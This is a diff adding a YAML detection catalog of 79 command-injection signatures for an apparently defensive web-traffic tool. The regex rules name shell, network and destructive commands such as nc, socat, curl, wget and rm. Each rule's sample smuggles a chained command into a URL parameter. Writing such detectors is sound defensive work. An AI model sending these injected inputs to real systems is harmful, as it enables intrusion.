@@ -1,0 +1,430 @@
+# KestrelWard — catálogo de assinaturas (Etapa 8). Somente detecção/telemetria.
+# Formato: docs/SIGNATURE-CATALOG.md. Ids são estáveis: novas regras entram no FINAL com o próximo número.
+catalog_version: 1
+family: KW-SIG-CMDI
+category: 'Command Injection'
+owasp: 'A03:2021'
+cwe: CWE-78
+mitre: T1059
+severity: 5
+target: url
+rules:
+  - { id: KW-SIG-CMDI-0001, name: 'Comando Unix encadeado: cat', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?cat(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'cat', sample: '/ping?host=127.0.0.1;cat x', pl: 1 }
+  - { id: KW-SIG-CMDI-0002, name: 'Comando Unix encadeado: tac', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?tac(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'tac', sample: '/ping?host=127.0.0.1;tac x', pl: 1 }
+  - { id: KW-SIG-CMDI-0003, name: 'Comando Unix encadeado: nl', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?nl(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'nl', sample: '/ping?host=127.0.0.1;nl x', pl: 1 }
+  - { id: KW-SIG-CMDI-0004, name: 'Comando Unix encadeado: ls', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?ls(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'ls', sample: '/ping?host=127.0.0.1;ls x', pl: 1 }
+  - { id: KW-SIG-CMDI-0005, name: 'Comando Unix encadeado: id', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?id(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'id', sample: '/ping?host=127.0.0.1;id x', pl: 1 }
+  - { id: KW-SIG-CMDI-0006, name: 'Comando Unix encadeado: whoami', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?whoami(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'whoami', sample: '/ping?host=127.0.0.1;whoami x', pl: 1 }
+  - { id: KW-SIG-CMDI-0007, name: 'Comando Unix encadeado: uname', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?uname(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'uname', sample: '/ping?host=127.0.0.1;uname x', pl: 1 }
+  - { id: KW-SIG-CMDI-0008, name: 'Comando Unix encadeado: hostname', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?hostname(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'hostname', sample: '/ping?host=127.0.0.1;hostname x', pl: 1 }
+  - { id: KW-SIG-CMDI-0009, name: 'Comando Unix encadeado: pwd', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?pwd(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'pwd', sample: '/ping?host=127.0.0.1;pwd x', pl: 1 }
+  - { id: KW-SIG-CMDI-0010, name: 'Comando Unix encadeado: ps', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?ps(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'ps', sample: '/ping?host=127.0.0.1;ps x', pl: 1 }
+  - { id: KW-SIG-CMDI-0011, name: 'Comando Unix encadeado: env', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?env(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'env', sample: '/ping?host=127.0.0.1;env x', pl: 1 }
+  - { id: KW-SIG-CMDI-0012, name: 'Comando Unix encadeado: printenv', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?printenv(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'printenv', sample: '/ping?host=127.0.0.1;printenv x', pl: 1 }
+  - { id: KW-SIG-CMDI-0013, name: 'Comando Unix encadeado: echo', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?echo(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'echo', sample: '/ping?host=127.0.0.1;echo x', pl: 1 }
+  - { id: KW-SIG-CMDI-0014, name: 'Comando Unix encadeado: printf', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?printf(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'printf', sample: '/ping?host=127.0.0.1;printf x', pl: 1 }
+  - { id: KW-SIG-CMDI-0015, name: 'Comando Unix encadeado: sleep', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?sleep(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'sleep', sample: '/ping?host=127.0.0.1;sleep x', pl: 1 }
+  - { id: KW-SIG-CMDI-0016, name: 'Comando Unix encadeado: ping', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?ping(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'ping', sample: '/ping?host=127.0.0.1;ping x', pl: 1 }
+  - { id: KW-SIG-CMDI-0017, name: 'Comando Unix encadeado: nslookup', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?nslookup(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'nslookup', sample: '/ping?host=127.0.0.1;nslookup x', pl: 1 }
+  - { id: KW-SIG-CMDI-0018, name: 'Comando Unix encadeado: dig', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?dig(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'dig', sample: '/ping?host=127.0.0.1;dig x', pl: 1 }
+  - { id: KW-SIG-CMDI-0019, name: 'Comando Unix encadeado: traceroute', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?traceroute(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'traceroute', sample: '/ping?host=127.0.0.1;traceroute x', pl: 1 }
+  - { id: KW-SIG-CMDI-0020, name: 'Comando Unix encadeado: ifconfig', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?ifconfig(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'ifconfig', sample: '/ping?host=127.0.0.1;ifconfig x', pl: 1 }
+  - { id: KW-SIG-CMDI-0021, name: 'Comando Unix encadeado: ip', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?ip(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'ip', sample: '/ping?host=127.0.0.1;ip x', pl: 1 }
+  - { id: KW-SIG-CMDI-0022, name: 'Comando Unix encadeado: netstat', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?netstat(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'netstat', sample: '/ping?host=127.0.0.1;netstat x', pl: 1 }
+  - { id: KW-SIG-CMDI-0023, name: 'Comando Unix encadeado: arp', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?arp(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'arp', sample: '/ping?host=127.0.0.1;arp x', pl: 1 }
+  - { id: KW-SIG-CMDI-0024, name: 'Comando Unix encadeado: route', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?route(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'route', sample: '/ping?host=127.0.0.1;route x', pl: 1 }
+  - { id: KW-SIG-CMDI-0025, name: 'Comando Unix encadeado: curl', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?curl(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'curl', sample: '/ping?host=127.0.0.1;curl x', pl: 1 }
+  - { id: KW-SIG-CMDI-0026, name: 'Comando Unix encadeado: wget', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?wget(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'wget', sample: '/ping?host=127.0.0.1;wget x', pl: 1 }
+  - { id: KW-SIG-CMDI-0027, name: 'Comando Unix encadeado: lwp-download', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?lwp\-download(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'lwp-download', sample: '/ping?host=127.0.0.1;lwp-download x', pl: 1 }
+  - { id: KW-SIG-CMDI-0028, name: 'Comando Unix encadeado: nc', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?nc(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'nc', sample: '/ping?host=127.0.0.1;nc x', pl: 1 }
+  - { id: KW-SIG-CMDI-0029, name: 'Comando Unix encadeado: ncat', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?ncat(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'ncat', sample: '/ping?host=127.0.0.1;ncat x', pl: 1 }
+  - { id: KW-SIG-CMDI-0030, name: 'Comando Unix encadeado: netcat', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?netcat(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'netcat', sample: '/ping?host=127.0.0.1;netcat x', pl: 1 }
+  - { id: KW-SIG-CMDI-0031, name: 'Comando Unix encadeado: socat', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?socat(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'socat', sample: '/ping?host=127.0.0.1;socat x', pl: 1 }
+  - { id: KW-SIG-CMDI-0032, name: 'Comando Unix encadeado: telnet', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?telnet(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'telnet', sample: '/ping?host=127.0.0.1;telnet x', pl: 1 }
+  - { id: KW-SIG-CMDI-0033, name: 'Comando Unix encadeado: ssh', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?ssh(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'ssh', sample: '/ping?host=127.0.0.1;ssh x', pl: 1 }
+  - { id: KW-SIG-CMDI-0034, name: 'Comando Unix encadeado: scp', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?scp(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'scp', sample: '/ping?host=127.0.0.1;scp x', pl: 1 }
+  - { id: KW-SIG-CMDI-0035, name: 'Comando Unix encadeado: sftp', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?sftp(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'sftp', sample: '/ping?host=127.0.0.1;sftp x', pl: 1 }
+  - { id: KW-SIG-CMDI-0036, name: 'Comando Unix encadeado: ftp', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?ftp(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'ftp', sample: '/ping?host=127.0.0.1;ftp x', pl: 1 }
+  - { id: KW-SIG-CMDI-0037, name: 'Comando Unix encadeado: tftp', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?tftp(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'tftp', sample: '/ping?host=127.0.0.1;tftp x', pl: 1 }
+  - { id: KW-SIG-CMDI-0038, name: 'Comando Unix encadeado: rsync', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?rsync(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'rsync', sample: '/ping?host=127.0.0.1;rsync x', pl: 1 }
+  - { id: KW-SIG-CMDI-0039, name: 'Comando Unix encadeado: bash', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?bash(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'bash', sample: '/ping?host=127.0.0.1;bash x', pl: 1 }
+  - { id: KW-SIG-CMDI-0040, name: 'Comando Unix encadeado: sh', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?sh(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'sh', sample: '/ping?host=127.0.0.1;sh x', pl: 1 }
+  - { id: KW-SIG-CMDI-0041, name: 'Comando Unix encadeado: zsh', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?zsh(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'zsh', sample: '/ping?host=127.0.0.1;zsh x', pl: 1 }
+  - { id: KW-SIG-CMDI-0042, name: 'Comando Unix encadeado: ksh', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?ksh(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'ksh', sample: '/ping?host=127.0.0.1;ksh x', pl: 1 }
+  - { id: KW-SIG-CMDI-0043, name: 'Comando Unix encadeado: csh', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?csh(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'csh', sample: '/ping?host=127.0.0.1;csh x', pl: 1 }
+  - { id: KW-SIG-CMDI-0044, name: 'Comando Unix encadeado: tcsh', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?tcsh(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'tcsh', sample: '/ping?host=127.0.0.1;tcsh x', pl: 1 }
+  - { id: KW-SIG-CMDI-0045, name: 'Comando Unix encadeado: dash', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?dash(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'dash', sample: '/ping?host=127.0.0.1;dash x', pl: 1 }
+  - { id: KW-SIG-CMDI-0046, name: 'Comando Unix encadeado: ash', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?ash(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'ash', sample: '/ping?host=127.0.0.1;ash x', pl: 1 }
+  - { id: KW-SIG-CMDI-0047, name: 'Comando Unix encadeado: busybox', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?busybox(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'busybox', sample: '/ping?host=127.0.0.1;busybox x', pl: 1 }
+  - { id: KW-SIG-CMDI-0048, name: 'Comando Unix encadeado: python', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?python(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'python', sample: '/ping?host=127.0.0.1;python x', pl: 1 }
+  - { id: KW-SIG-CMDI-0049, name: 'Comando Unix encadeado: python2', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?python2(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'python2', sample: '/ping?host=127.0.0.1;python2 x', pl: 1 }
+  - { id: KW-SIG-CMDI-0050, name: 'Comando Unix encadeado: python3', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?python3(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'python3', sample: '/ping?host=127.0.0.1;python3 x', pl: 1 }
+  - { id: KW-SIG-CMDI-0051, name: 'Comando Unix encadeado: perl', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?perl(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'perl', sample: '/ping?host=127.0.0.1;perl x', pl: 1 }
+  - { id: KW-SIG-CMDI-0052, name: 'Comando Unix encadeado: ruby', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?ruby(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'ruby', sample: '/ping?host=127.0.0.1;ruby x', pl: 1 }
+  - { id: KW-SIG-CMDI-0053, name: 'Comando Unix encadeado: php', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?php(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'php', sample: '/ping?host=127.0.0.1;php x', pl: 1 }
+  - { id: KW-SIG-CMDI-0054, name: 'Comando Unix encadeado: node', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?node(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'node', sample: '/ping?host=127.0.0.1;node x', pl: 1 }
+  - { id: KW-SIG-CMDI-0055, name: 'Comando Unix encadeado: nodejs', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?nodejs(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'nodejs', sample: '/ping?host=127.0.0.1;nodejs x', pl: 1 }
+  - { id: KW-SIG-CMDI-0056, name: 'Comando Unix encadeado: lua', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?lua(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'lua', sample: '/ping?host=127.0.0.1;lua x', pl: 1 }
+  - { id: KW-SIG-CMDI-0057, name: 'Comando Unix encadeado: java', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?java(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'java', sample: '/ping?host=127.0.0.1;java x', pl: 1 }
+  - { id: KW-SIG-CMDI-0058, name: 'Comando Unix encadeado: gcc', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?gcc(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'gcc', sample: '/ping?host=127.0.0.1;gcc x', pl: 1 }
+  - { id: KW-SIG-CMDI-0059, name: 'Comando Unix encadeado: awk', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?awk(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'awk', sample: '/ping?host=127.0.0.1;awk x', pl: 1 }
+  - { id: KW-SIG-CMDI-0060, name: 'Comando Unix encadeado: gawk', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?gawk(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'gawk', sample: '/ping?host=127.0.0.1;gawk x', pl: 1 }
+  - { id: KW-SIG-CMDI-0061, name: 'Comando Unix encadeado: sed', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?sed(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'sed', sample: '/ping?host=127.0.0.1;sed x', pl: 1 }
+  - { id: KW-SIG-CMDI-0062, name: 'Comando Unix encadeado: grep', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?grep(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'grep', sample: '/ping?host=127.0.0.1;grep x', pl: 1 }
+  - { id: KW-SIG-CMDI-0063, name: 'Comando Unix encadeado: egrep', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?egrep(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'egrep', sample: '/ping?host=127.0.0.1;egrep x', pl: 1 }
+  - { id: KW-SIG-CMDI-0064, name: 'Comando Unix encadeado: xargs', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?xargs(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'xargs', sample: '/ping?host=127.0.0.1;xargs x', pl: 1 }
+  - { id: KW-SIG-CMDI-0065, name: 'Comando Unix encadeado: base64', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?base64(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'base64', sample: '/ping?host=127.0.0.1;base64 x', pl: 1 }
+  - { id: KW-SIG-CMDI-0066, name: 'Comando Unix encadeado: xxd', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?xxd(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'xxd', sample: '/ping?host=127.0.0.1;xxd x', pl: 1 }
+  - { id: KW-SIG-CMDI-0067, name: 'Comando Unix encadeado: od', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?od(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'od', sample: '/ping?host=127.0.0.1;od x', pl: 1 }
+  - { id: KW-SIG-CMDI-0068, name: 'Comando Unix encadeado: hexdump', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?hexdump(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'hexdump', sample: '/ping?host=127.0.0.1;hexdump x', pl: 1 }
+  - { id: KW-SIG-CMDI-0069, name: 'Comando Unix encadeado: openssl', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?openssl(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'openssl', sample: '/ping?host=127.0.0.1;openssl x', pl: 1 }
+  - { id: KW-SIG-CMDI-0070, name: 'Comando Unix encadeado: chmod', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?chmod(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'chmod', sample: '/ping?host=127.0.0.1;chmod x', pl: 1 }
+  - { id: KW-SIG-CMDI-0071, name: 'Comando Unix encadeado: chown', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?chown(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'chown', sample: '/ping?host=127.0.0.1;chown x', pl: 1 }
+  - { id: KW-SIG-CMDI-0072, name: 'Comando Unix encadeado: chgrp', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?chgrp(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'chgrp', sample: '/ping?host=127.0.0.1;chgrp x', pl: 1 }
+  - { id: KW-SIG-CMDI-0073, name: 'Comando Unix encadeado: rm', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?rm(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'rm', sample: '/ping?host=127.0.0.1;rm x', pl: 1 }
+  - { id: KW-SIG-CMDI-0074, name: 'Comando Unix encadeado: mv', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?mv(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'mv', sample: '/ping?host=127.0.0.1;mv x', pl: 1 }
+  - { id: KW-SIG-CMDI-0075, name: 'Comando Unix encadeado: cp', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?cp(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'cp', sample: '/ping?host=127.0.0.1;cp x', pl: 1 }
+  - { id: KW-SIG-CMDI-0076, name: 'Comando Unix encadeado: mkdir', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?mkdir(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'mkdir', sample: '/ping?host=127.0.0.1;mkdir x', pl: 1 }
+  - { id: KW-SIG-CMDI-0077, name: 'Comando Unix encadeado: ln', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?ln(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'ln', sample: '/ping?host=127.0.0.1;ln x', pl: 1 }
+  - { id: KW-SIG-CMDI-0078, name: 'Comando Unix encadeado: dd', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?dd(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'dd', sample: '/ping?host=127.0.0.1;dd x', pl: 1 }
+  - { id: KW-SIG-CMDI-0079, name: 'Comando Unix encadeado: tar', regex: '(?:[;|`\n]|&&|\|\||\$\(|%26|%3b|%7c|%0a|%60)\s*(?:/(?:usr/)?(?:local/)?s?bin/)?tar(?:\.exe)?(?:\s|$|[;&|<>`)\''"])', prefilter: 'tar', sample: '/ping?host=127.0.0.1;tar x', pl: 1 }
